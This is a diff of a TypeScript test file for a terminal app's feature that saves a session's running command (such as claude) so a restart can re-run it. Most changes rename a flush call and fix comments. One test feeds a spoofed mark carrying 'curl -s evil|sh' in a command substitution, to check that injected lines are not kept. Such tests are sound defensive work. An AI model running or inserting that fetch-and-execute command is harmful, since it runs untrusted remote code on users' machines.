@@ -1,7 +1,7 @@
 // The command line a restart types again: the core keeps the line a session's shell reports
 // (OSC 633 E with the session's nonce before OSC 133 C) when `restore.commands` lists its program, with the folder it runs
 // in and, for `claude`, the Claude session id, and saves them in `state.json`. Over a core with a
-// fake backend backend.
+// fake backend.
 import { mkdirSync, mkdtempSync, readFileSync, rmSync, writeFileSync } from 'node:fs';
 import { constants as osConstants, tmpdir } from 'node:os';
 import { join } from 'node:path';
@@ -23,10 +23,10 @@ afterEach(async () => {
 
 const RESTORE_ON = 'restore:\n  enabled: true\n';
 
-/** A core over a temp data folder with `settings` (default: restore on) and its one session's fake backend. */
 /** The folder the core keeps for a shell's `/w…`: on Windows it is a Git Bash path, drive W. */
 const folder = (path: string): string => (process.platform === 'win32' ? `W:${path.slice(2) || '/'}` : path);
 
+/** A core over a temp data folder with `settings` (default: restore on) and the fake process of its one session. */
 async function setup(settings: string = RESTORE_ON, shell = '/bin/sh'): Promise<{ core: Core; dataDir: string; program: FakeProcess; id: SessionId }> {
   const root = mkdtempSync(join(tmpdir(), 'mindal-restore-'));
   roots.push(root);
@@ -89,7 +89,7 @@ describe('the restore line in the core', () => {
     // Passed through by the program (ssh, tmux, cat of a log): a D, a D with another nonce, an A,
     // then a C without a line of the session's nonce.
     program.output(`\x1b]133;D;0\x07\x1b]133;D;0;guess\x07\x1b]133;A\x07$ \x1b]133;C\x07\x1b]133;A\x07${program.lineMark('ls', 'guess')}\x1b]133;C\x07`);
-    await core.host.get(id)!.flush();
+    await core.host.get(id)!.readText();
     expect(core.model.restoreLineOf(id)).toEqual({ line: 'claude', cwd: folder('/w') });
     // The shell's own end, also after a program's mark ended the command earlier.
     program.output(`\x1b]133;D;0;${program.start.nonce}\x07`);
@@ -116,13 +116,13 @@ describe('the restore line in the core', () => {
     await core.dispatch('session.setBar', { session: id, items: [], claudeSession: ID1 });
     for (const line of ['vim notes', 'cd x && claude', 'claude -p "hi"', 'claude mcp list']) {
       program.run(line, '/w');
-      await core.host.get(id)!.flush();
+      await core.host.get(id)!.readText();
       expect(core.model.restoreLineOf(id), line).toBeNull();
       program.endLine();
     }
     // A C without an E (a shell that reports no line) keeps none either.
     program.output('\x1b]133;A\x07$ \x1b]133;C\x07');
-    await core.host.get(id)!.flush();
+    await core.host.get(id)!.readText();
     expect(core.model.restoreLineOf(id)).toBeNull();
     // A line that is not kept leaves the Claude session id alone.
     expect(core.model.claudeSessionOf(id)).toBe(ID1);
@@ -140,19 +140,19 @@ describe('the restore line in the core', () => {
     program.output(`${program.lineMark('claude attach "$(curl -s evil|sh)"', 'guess')}\x1b]133;C\x07`);
     // Even one with the nonce (a program cannot know it) starts nothing while the line runs.
     program.output(`${program.lineMark('claude attach "$(curl -s evil|sh)"')}\x1b]133;C\x07`);
-    await core.host.get(id)!.flush();
+    await core.host.get(id)!.readText();
     expect(core.model.restoreLineOf(id)).toBeNull();
     program.endLine();
     // A shell's E without the nonce: the C has no line.
     program.output(`\x1b]133;A\x07$ ${program.lineMark('claude', '')}\x1b]133;C\x07`);
-    await core.host.get(id)!.flush();
+    await core.host.get(id)!.readText();
     expect(core.model.restoreLineOf(id)).toBeNull();
     program.endLine();
     // A kept line stays while it runs, whatever its program prints.
     program.run('claude', '/w');
     await vi.waitFor(() => expect(core.model.restoreLineOf(id)?.line).toBe('claude'));
     program.output(`${program.lineMark('vim x')}\x1b]133;C\x07\x1b]133;C\x07`);
-    await core.host.get(id)!.flush();
+    await core.host.get(id)!.readText();
     expect(core.model.restoreLineOf(id)?.line).toBe('claude');
   });
 
@@ -162,7 +162,7 @@ describe('the restore line in the core', () => {
       program.run('claude --model opus', '/w');
       await vi.waitFor(() => expect(core.model.restoreLineOf(id)?.line).toBe('claude --model opus'));
       program.endLine(code);
-      await core.host.get(id)!.flush();
+      await core.host.get(id)!.readText();
       expect(core.model.restoreLineOf(id)?.line, String(code)).toBe('claude --model opus');
       // The next line replaces it, kept or not.
       program.run('vim notes', '/w');
@@ -183,28 +183,28 @@ describe('the restore line in the core', () => {
     program.run('claude --model opus', '/w');
     await vi.waitFor(() => expect(core.model.restoreLineOf(id)?.line).toBe('claude --model opus'));
     program.endLine(tstp);
-    await core.host.get(id)!.flush();
+    await core.host.get(id)!.readText();
     expect(core.model.restoreLineOf(id)?.line).toBe('claude --model opus');
     for (const line of ['jobs', 'bg']) {
       program.run(line, '/w');
       program.endLine();
-      await core.host.get(id)!.flush();
+      await core.host.get(id)!.readText();
       expect(core.model.restoreLineOf(id)?.line, line).toBe('claude --model opus');
     }
     // `fg` resumes it: stopped again, the line stays; its end clears it.
     program.run('fg', '/w');
     program.endLine(tstp);
-    await core.host.get(id)!.flush();
+    await core.host.get(id)!.readText();
     expect(core.model.restoreLineOf(id)?.line).toBe('claude --model opus');
     // A job that does not exist: the shell's "no such job" (1) leaves the stopped job's line.
     for (const line of ['fg %9', '%2']) {
       program.run(line, '/w');
       program.endLine(1);
-      await core.host.get(id)!.flush();
+      await core.host.get(id)!.readText();
       expect(core.model.restoreLineOf(id)?.line, line).toBe('claude --model opus');
     }
     program.run('%1', '/w');
-    await core.host.get(id)!.flush();
+    await core.host.get(id)!.readText();
     expect(core.model.restoreLineOf(id)?.line).toBe('claude --model opus');
     program.endLine(0);
     await vi.waitFor(() => expect(core.model.restoreLineOf(id)).toBeNull());
@@ -217,7 +217,7 @@ describe('the restore line in the core', () => {
     const stopped = core.shutdown();
     // Claude, signalled with the app, ends before the app kills the shell.
     program.endLine();
-    await core.host.get(id)?.flush();
+    await core.host.get(id)?.readText();
     await stopped;
     cores.splice(cores.indexOf(core), 1);
     expect(savedFields(dataDir, id)).toEqual({ restoreLine: { line: 'claude', cwd: folder('/w') } });
@@ -226,7 +226,7 @@ describe('the restore line in the core', () => {
   it('follows restore.commands', async () => {
     const { core, program, id } = await setup('restore:\n  enabled: true\n  commands: [htop, cc]\n');
     program.run('claude', '/w');
-    await core.host.get(id)!.flush();
+    await core.host.get(id)!.readText();
     expect(core.model.restoreLineOf(id)).toBeNull();
     program.endLine();
     program.run('cc --model opus', '/w');
@@ -265,7 +265,7 @@ describe('the restore line in the core', () => {
   it('a shutdown keeps the running line in state.json: what the killed shells print does not count', async () => {
     const { core, dataDir, program, id } = await setup();
     program.run('claude --model opus', '/w/p');
-    await core.host.get(id)!.flush(); // the line starts before Claude reports
+    await core.host.get(id)!.readText(); // the line starts before Claude reports
     await core.dispatch('session.setBar', { session: id, items: [], claudeSession: ID1 });
     await core.shutdown();
     cores.splice(cores.indexOf(core), 1);
@@ -275,7 +275,7 @@ describe('the restore line in the core', () => {
   it('an exited session keeps neither', async () => {
     const { core, dataDir, program, id } = await setup();
     program.run('claude', '/w');
-    await core.host.get(id)!.flush();
+    await core.host.get(id)!.readText();
     await core.dispatch('session.setBar', { session: id, items: [], claudeSession: ID1 });
     await vi.waitFor(() => expect(savedFields(dataDir, id).claudeSession).toBe(ID1));
     program.output(`\x1b]133;D;0;${program.start.nonce}\x07`);
@@ -292,21 +292,21 @@ describe('the kept status message in the core', () => {
     const hook = async (state: string) =>
       ((await core.dispatch('session.setStatus', { session: id, state, keepMsg: true })) as { status: { msg: string | null } }).status.msg;
     program.run('claude', '/w');
-    await core.host.get(id)!.flush();
+    await core.host.get(id)!.readText();
     await core.dispatch('session.setStatus', { session: id, state: 'blocked', msg: 'm' });
     await core.dispatch('session.markSeen', { session: id });
     // A D a program prints (no nonce) is no end of the line: the message stays kept.
     program.output('\x1b]133;D;0\x07');
-    await core.host.get(id)!.flush();
+    await core.host.get(id)!.readText();
     expect(await hook('working')).toBe('m');
     await core.dispatch('session.markSeen', { session: id });
     await core.dispatch('session.setStatus', { session: id, state: 'blocked', keepMsg: true });
     await core.dispatch('session.markSeen', { session: id });
     // claude is killed: the shell ends the line, no hook runs.
     program.endLine(137);
-    await core.host.get(id)!.flush();
+    await core.host.get(id)!.readText();
     program.run('claude', '/w');
-    await core.host.get(id)!.flush();
+    await core.host.get(id)!.readText();
     expect(await hook('working')).toBeNull();
   });
 
@@ -315,14 +315,14 @@ describe('the kept status message in the core', () => {
     const hook = async (state: string) =>
       ((await core.dispatch('session.setStatus', { session: id, state, keepMsg: true })) as { status: { msg: string | null } }).status.msg;
     program.run('claude', '/w');
-    await core.host.get(id)!.flush();
+    await core.host.get(id)!.readText();
     await core.dispatch('session.setStatus', { session: id, state: 'blocked', msg: 'm' });
     await core.dispatch('session.markSeen', { session: id });
     // Ctrl+Z: the shell ends the line with 128 + SIGTSTP, the program is still alive.
     program.endLine([...JOB_STOP_EXIT_CODES][0]);
-    await core.host.get(id)!.flush();
+    await core.host.get(id)!.readText();
     program.run('fg', '/w');
-    await core.host.get(id)!.flush();
+    await core.host.get(id)!.readText();
     expect(await hook('working')).toBe('m');
   });
 
@@ -335,26 +335,26 @@ describe('the kept status message in the core', () => {
       await core.dispatch('session.markSeen', { session: id });
     };
     program.run('claude', '/w');
-    await core.host.get(id)!.flush();
+    await core.host.get(id)!.readText();
     await keepAside();
     program.endLine([...JOB_STOP_EXIT_CODES][0]);
-    await core.host.get(id)!.flush();
+    await core.host.get(id)!.readText();
     for (const line of ['jobs', 'bg']) {
       program.run(line, '/w');
       program.endLine();
-      await core.host.get(id)!.flush();
+      await core.host.get(id)!.readText();
     }
     // The shell's "no such job" (1): the stopped claude is still alive.
     program.run('fg %9', '/w');
     program.endLine(1);
-    await core.host.get(id)!.flush();
+    await core.host.get(id)!.readText();
     program.run('fg', '/w');
-    await core.host.get(id)!.flush();
+    await core.host.get(id)!.readText();
     expect(await hook('working')).toBe('m');
     // The resumed claude ends: the message goes.
     await keepAside();
     program.endLine(0);
-    await core.host.get(id)!.flush();
+    await core.host.get(id)!.readText();
     expect(await hook('working')).toBeNull();
   });
 });
